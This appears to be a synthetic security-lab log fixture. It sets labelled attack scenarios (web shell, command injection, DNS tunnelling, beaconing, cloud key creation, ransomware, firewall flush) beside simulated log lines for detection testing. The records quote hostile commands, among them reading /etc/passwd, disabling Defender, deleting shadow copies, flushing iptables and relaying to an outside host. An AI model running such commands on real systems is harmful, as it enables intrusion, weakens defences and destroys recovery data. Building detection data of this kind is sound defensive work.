+2026-10-30T02:52:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" ParentImage="C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" CommandLine="powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\Public\lab.ps1"
+
+# CASE=CASE-077 | RULE_LABEL=LAB-077 | VARIANT=Baseline | SCENARIO=Web Shell File Created
+2026-10-30T02:59:00+00:00 WEB-01 apache_access: 10.10.5.20 - - "POST /uploads/diag.php?cmd=id HTTP/1.1" 200 418
+2026-10-30T02:59:00+00:00 WEB-01 audit: php-fpm executed "/bin/sh -c id" as www-data
+
+# CASE=CASE-078 | RULE_LABEL=LAB-078 | VARIANT=Burst | SCENARIO=Web Shell File Created
+2026-10-30T03:06:00+00:00 WEB-01 apache_access: 10.10.5.20 - - "POST /uploads/diag.php?cmd=id HTTP/1.1" 200 418
+2026-10-30T03:06:00+00:00 WEB-01 audit: php-fpm executed "/bin/sh -c id" as www-data
+
+# CASE=CASE-079 | RULE_LABEL=LAB-079 | VARIANT=Off-hours | SCENARIO=Web Shell File Created
+2026-10-30T03:13:00+00:00 WEB-01 apache_access: 10.10.5.20 - - "POST /uploads/diag.php?cmd=id HTTP/1.1" 200 418
+2026-10-30T03:13:00+00:00 WEB-01 audit: php-fpm executed "/bin/sh -c id" as www-data
+
+# CASE=CASE-080 | RULE_LABEL=LAB-080 | VARIANT=Cross-source | SCENARIO=Web Shell File Created
+2026-10-30T03:20:00+00:00 WEB-01 apache_access: 10.10.5.20 - - "POST /uploads/diag.php?cmd=id HTTP/1.1" 200 418
+2026-10-30T03:20:00+00:00 WEB-01 audit: php-fpm executed "/bin/sh -c id" as www-data
+
+# CASE=CASE-081 | RULE_LABEL=LAB-081 | VARIANT=Baseline | SCENARIO=Web Command Injection
+2026-10-30T03:27:00+00:00 WEB-01 nginx_access: 10.10.5.20 - - "GET /search?q=%3Bcat%20/etc/passwd HTTP/1.1" 200 921
+2026-10-30T03:27:00+00:00 WEB-01 audit: process="/bin/sh" parent="php-fpm" command="cat /etc/passwd"
+
+# CASE=CASE-082 | RULE_LABEL=LAB-082 | VARIANT=Burst | SCENARIO=Web Command Injection
+2026-10-30T03:34:00+00:00 WEB-01 nginx_access: 10.10.5.20 - - "GET /search?q=%3Bcat%20/etc/passwd HTTP/1.1" 200 921
+2026-10-30T03:34:00+00:00 WEB-01 audit: process="/bin/sh" parent="php-fpm" command="cat /etc/passwd"
+
+# CASE=CASE-083 | RULE_LABEL=LAB-083 | VARIANT=Off-hours | SCENARIO=Web Command Injection
+2026-10-30T03:41:00+00:00 WEB-01 nginx_access: 10.10.5.20 - - "GET /search?q=%3Bcat%20/etc/passwd HTTP/1.1" 200 921
+2026-10-30T03:41:00+00:00 WEB-01 audit: process="/bin/sh" parent="php-fpm" command="cat /etc/passwd"
+
+# CASE=CASE-084 | RULE_LABEL=LAB-084 | VARIANT=Cross-source | SCENARIO=Web Command Injection
+2026-10-30T03:48:00+00:00 WEB-01 nginx_access: 10.10.5.20 - - "GET /search?q=%3Bcat%20/etc/passwd HTTP/1.1" 200 921
+2026-10-30T03:48:00+00:00 WEB-01 audit: process="/bin/sh" parent="php-fpm" command="cat /etc/passwd"
+
+# CASE=CASE-085 | RULE_LABEL=LAB-085 | VARIANT=Baseline | SCENARIO=SQL Injection Pattern
+2026-10-30T03:55:00+00:00 WEB-DB app_security: request_id=LAB-085 path=/login parameter=user payload=OR_1_EQ_1 db_query=SELECT_users_WHERE_name
+
+# CASE=CASE-086 | RULE_LABEL=LAB-086 | VARIANT=Burst | SCENARIO=SQL Injection Pattern
+2026-10-30T04:02:00+00:00 WEB-DB app_security: request_id=LAB-086 path=/login parameter=user payload=OR_1_EQ_1 db_query=SELECT_users_WHERE_name
+
+# CASE=CASE-087 | RULE_LABEL=LAB-087 | VARIANT=Off-hours | SCENARIO=SQL Injection Pattern
+2026-10-30T04:09:00+00:00 WEB-DB app_security: request_id=LAB-087 path=/login parameter=user payload=OR_1_EQ_1 db_query=SELECT_users_WHERE_name
+
+# CASE=CASE-088 | RULE_LABEL=LAB-088 | VARIANT=Cross-source | SCENARIO=SQL Injection Pattern
+2026-10-30T04:16:00+00:00 WEB-DB app_security: request_id=LAB-088 path=/login parameter=user payload=OR_1_EQ_1 db_query=SELECT_users_WHERE_name
+
+# CASE=CASE-089 | RULE_LABEL=LAB-089 | VARIANT=Baseline | SCENARIO=DNS Tunneling Indicators
+2026-10-30T04:23:00+00:00 DNS-01 named[900]: client 10.10.5.20#53001 query: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.lab-example.invalid IN TXT + (10.10.5.1)
+2026-10-30T04:23:00+00:00 DNS-01 dns_analytics: client=10.10.5.20 unique_subdomains=186 window=5m txt_queries=142
+
+# CASE=CASE-090 | RULE_LABEL=LAB-090 | VARIANT=Burst | SCENARIO=DNS Tunneling Indicators
+2026-10-30T04:30:00+00:00 DNS-01 named[900]: client 10.10.5.20#53001 query: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.lab-example.invalid IN TXT + (10.10.5.1)
+2026-10-30T04:30:00+00:00 DNS-01 dns_analytics: client=10.10.5.20 unique_subdomains=186 window=5m txt_queries=142
+
+# CASE=CASE-091 | RULE_LABEL=LAB-091 | VARIANT=Off-hours | SCENARIO=DNS Tunneling Indicators
+2026-10-30T04:37:00+00:00 DNS-01 named[900]: client 10.10.5.20#53001 query: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.lab-example.invalid IN TXT + (10.10.5.1)
+2026-10-30T04:37:00+00:00 DNS-01 dns_analytics: client=10.10.5.20 unique_subdomains=186 window=5m txt_queries=142
+
+# CASE=CASE-092 | RULE_LABEL=LAB-092 | VARIANT=Cross-source | SCENARIO=DNS Tunneling Indicators
+2026-10-30T04:44:00+00:00 DNS-01 named[900]: client 10.10.5.20#53001 query: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.lab-example.invalid IN TXT + (10.10.5.1)
+2026-10-30T04:44:00+00:00 DNS-01 dns_analytics: client=10.10.5.20 unique_subdomains=186 window=5m txt_queries=142
+
+# CASE=CASE-093 | RULE_LABEL=LAB-093 | VARIANT=Baseline | SCENARIO=Rare External HTTP Beaconing
+2026-10-30T04:51:00+00:00 proxy: src=10.10.5.20 dst=198.51.100.25 method=GET uri=/api/check status=200 bytes_out=214 interval_seconds=60 user_agent="LabAgent/1.0"
+
+# CASE=CASE-094 | RULE_LABEL=LAB-094 | VARIANT=Burst | SCENARIO=Rare External HTTP Beaconing
+2026-10-30T04:58:00+00:00 proxy: src=10.10.5.20 dst=198.51.100.25 method=GET uri=/api/check status=200 bytes_out=214 interval_seconds=60 user_agent="LabAgent/1.0"
+
+# CASE=CASE-095 | RULE_LABEL=LAB-095 | VARIANT=Off-hours | SCENARIO=Rare External HTTP Beaconing
+2026-10-30T05:05:00+00:00 proxy: src=10.10.5.20 dst=198.51.100.25 method=GET uri=/api/check status=200 bytes_out=214 interval_seconds=60 user_agent="LabAgent/1.0"
+
+# CASE=CASE-096 | RULE_LABEL=LAB-096 | VARIANT=Cross-source | SCENARIO=Rare External HTTP Beaconing
+2026-10-30T05:12:00+00:00 proxy: src=10.10.5.20 dst=198.51.100.25 method=GET uri=/api/check status=200 bytes_out=214 interval_seconds=60 user_agent="LabAgent/1.0"
+
+# CASE=CASE-097 | RULE_LABEL=LAB-097 | VARIANT=Baseline | SCENARIO=Cloud Access Key Created
+2026-10-30T05:19:00+00:00 cloudtrail: eventName=CreateAccessKey eventSource=iam.amazonaws.com userIdentity.userName="svc_backup" sourceIPAddress=203.0.113.77 responseElements.accessKey.accessKeyId="AKIAEXAMPLELAB"
+
+# CASE=CASE-098 | RULE_LABEL=LAB-098 | VARIANT=Burst | SCENARIO=Cloud Access Key Created
+2026-10-30T05:26:00+00:00 cloudtrail: eventName=CreateAccessKey eventSource=iam.amazonaws.com userIdentity.userName="helpdesk" sourceIPAddress=203.0.113.77 responseElements.accessKey.accessKeyId="AKIAEXAMPLELAB"
+
+# CASE=CASE-099 | RULE_LABEL=LAB-099 | VARIANT=Off-hours | SCENARIO=Cloud Access Key Created
+2026-10-30T05:33:00+00:00 cloudtrail: eventName=CreateAccessKey eventSource=iam.amazonaws.com userIdentity.userName="admin" sourceIPAddress=203.0.113.77 responseElements.accessKey.accessKeyId="AKIAEXAMPLELAB"
+
+# CASE=CASE-100 | RULE_LABEL=LAB-100 | VARIANT=Cross-source | SCENARIO=Cloud Access Key Created
+2026-10-30T05:40:00+00:00 cloudtrail: eventName=CreateAccessKey eventSource=iam.amazonaws.com userIdentity.userName="analyst" sourceIPAddress=203.0.113.77 responseElements.accessKey.accessKeyId="AKIAEXAMPLELAB"
+
+# CASE=CASE-101 | RULE_LABEL=LAB-101 | VARIANT=Baseline | SCENARIO=Cloud Storage Made Public
+2026-10-30T05:47:00+00:00 cloud_audit: eventName=PutBucketAcl bucketName=lab-demo-bucket acl="AllUsers:READ" sourceIPAddress=203.0.113.77 userIdentity="deploy"
+2026-10-30T05:47:00+00:00 cloud_config: resource=lab-demo-bucket publicAccess=true finding=PUBLIC_READ
+
+# CASE=CASE-102 | RULE_LABEL=LAB-102 | VARIANT=Burst | SCENARIO=Cloud Storage Made Public
+2026-10-30T05:54:00+00:00 cloud_audit: eventName=PutBucketAcl bucketName=lab-demo-bucket acl="AllUsers:READ" sourceIPAddress=203.0.113.77 userIdentity="svc_backup"
+2026-10-30T05:54:00+00:00 cloud_config: resource=lab-demo-bucket publicAccess=true finding=PUBLIC_READ
+
+# CASE=CASE-103 | RULE_LABEL=LAB-103 | VARIANT=Off-hours | SCENARIO=Cloud Storage Made Public
+2026-10-30T06:01:00+00:00 cloud_audit: eventName=PutBucketAcl bucketName=lab-demo-bucket acl="AllUsers:READ" sourceIPAddress=203.0.113.77 userIdentity="helpdesk"
+2026-10-30T06:01:00+00:00 cloud_config: resource=lab-demo-bucket publicAccess=true finding=PUBLIC_READ
+
+# CASE=CASE-104 | RULE_LABEL=LAB-104 | VARIANT=Cross-source | SCENARIO=Cloud Storage Made Public
+2026-10-30T06:08:00+00:00 cloud_audit: eventName=PutBucketAcl bucketName=lab-demo-bucket acl="AllUsers:READ" sourceIPAddress=203.0.113.77 userIdentity="admin"
+2026-10-30T06:08:00+00:00 cloud_config: resource=lab-demo-bucket publicAccess=true finding=PUBLIC_READ
+
+# CASE=CASE-105 | RULE_LABEL=LAB-105 | VARIANT=Baseline | SCENARIO=Unsecured Credentials in Files
+2026-10-30T06:15:00+00:00 LINUX-APP-02 audit: SYSCALL arch=c000003e syscall=257 success=yes comm="cat" exe="/usr/bin/cat" name="/opt/siem_rag_detector/.env" uid=1004 auid=1004 key="credential_file_read"
+
+# CASE=CASE-106 | RULE_LABEL=LAB-106 | VARIANT=Baseline | SCENARIO=Endpoint Security Control Disabled
+2026-10-30T06:22:00+00:00 WIN-CLIENT-03 Microsoft-Windows-Windows Defender EventID=5001 State="Real-time protection disabled" User="LAB\helpdesk"
+2026-10-30T06:22:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" CommandLine="powershell.exe -Command Set-MpPreference -DisableRealtimeMonitoring $true"
+
+# CASE=CASE-107 | RULE_LABEL=LAB-107 | VARIANT=Burst | SCENARIO=Mass File Encryption Activity
+2026-10-30T06:29:00+00:00 WIN-SRV-04 Sysmon EventID=11 Image="C:\ProgramData\Lab\locker_sim.exe" TargetFilename="C:\Shares\Finance\Q3_Report.xlsx.encrypted"
+2026-10-30T06:29:01+00:00 WIN-SRV-04 Sysmon EventID=1 Image="C:\Windows\System32\vssadmin.exe" CommandLine="vssadmin.exe delete shadows /all /quiet"
+
+# CASE=CASE-108 | RULE_LABEL=LAB-108 | VARIANT=Burst | SCENARIO=Internal Network Service Discovery
+2026-10-30T06:36:00+00:00 FW-EDGE-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=10.10.5.20 DST=10.10.8.15 PROTO=TCP SPT=49122 DPT=22 WINDOW=1024 SYN
+2026-10-30T06:36:01+00:00 FW-EDGE-01 netflow_analytics: src=10.10.5.20 dst_subnet=10.10.8.0/24 unique_dst_ports=64 window=10s pattern="SYN_SCAN"
+
+# CASE=CASE-109 | RULE_LABEL=LAB-109 | VARIANT=Baseline | SCENARIO=Unauthorized Remote Access Software
+2026-10-30T06:43:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Users\Public\Downloads\RemoteSupportTool.exe" User="LAB\svc_backup" CommandLine="RemoteSupportTool.exe --unattended --relay 198.51.100.25"
+2026-10-30T06:43:02+00:00 proxy: src=10.10.5.20 dst=198.51.100.25 method=CONNECT uri=relay.lab-example.invalid:443 status=200
+
+# CASE=CASE-110 | RULE_LABEL=LAB-110 | VARIANT=Baseline | SCENARIO=System Firewall Rule Disabled or Flushed
+2026-10-30T06:50:00+00:00 LINUX-WEB-01 sudo: deploy : TTY=pts/2 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/iptables -F
+2026-10-30T06:50:01+00:00 LINUX-WEB-01 audit: NETFILTER_CFG table=filter family=2 entries=4 op=iptables_flush
